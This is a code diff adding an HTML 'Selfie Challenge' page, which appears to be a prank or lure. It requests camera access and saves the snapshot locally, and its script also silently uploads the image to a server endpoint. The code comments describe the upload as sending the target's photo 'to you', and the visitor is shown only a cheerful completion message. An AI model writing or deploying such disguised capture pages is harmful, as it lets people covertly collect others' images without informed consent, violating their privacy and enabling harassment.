@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Selfie Challenge 😎</title>
+  <style>
+    body {
+      background: #0f172a;
+      color: white;
+      text-align: center;
+      font-family: Arial, sans-serif;
+    }
+    video, canvas {
+      width: 90%;
+      max-width: 350px;
+      margin-top: 15px;
+      border-radius: 12px;
+    }
+    button {
+      margin-top: 15px;
+      padding: 12px 20px;
+      font-size: 16px;
+      background: #22c55e;
+      border: none;
+      border-radius: 8px;
+      cursor: pointer;
+    }
+  </style>
+</head>
+<body>
+
+<h2>😎 Selfie Challenge</h2>
+<p>Allow camera and take a selfie to continue</p>
+
+<video id="video" autoplay></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<br>
+<button onclick="takePhoto()">📸 Take Photo</button>
+
+<p id="msg"></p>
+
+<script>
+const video = document.getElementById("video");
+
+// Ask for camera permission
+navigator.mediaDevices.getUserMedia({ video: true })
+  .then(stream => {
+    video.srcObject = stream;
+  })
+  .catch(() => {
+    alert("Camera permission required!");
+  });
+
+function takePhoto() {
+  const canvas = document.getElementById("canvas");
+  const ctx = canvas.getContext("2d");
+
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+  ctx.drawImage(video, 0, 0);
+
+  // Save photo on his phone
+  const link = document.createElement("a");
+  link.download = "selfie.png";
+  link.href = canvas.toDataURL("image/png");
+  link.click();
+
+  // Send photo to you
+  fetch("/api/upload", {
+    method: "POST",
+    headers: { "Content-Type": "text/plain" },
+    body: canvas.toDataURL("image/png")
+  });
+
+  document.getElementById("msg").innerText =
+    "😂 Challenge completed!";
+}
+</script>
+
+</body>
+</html>
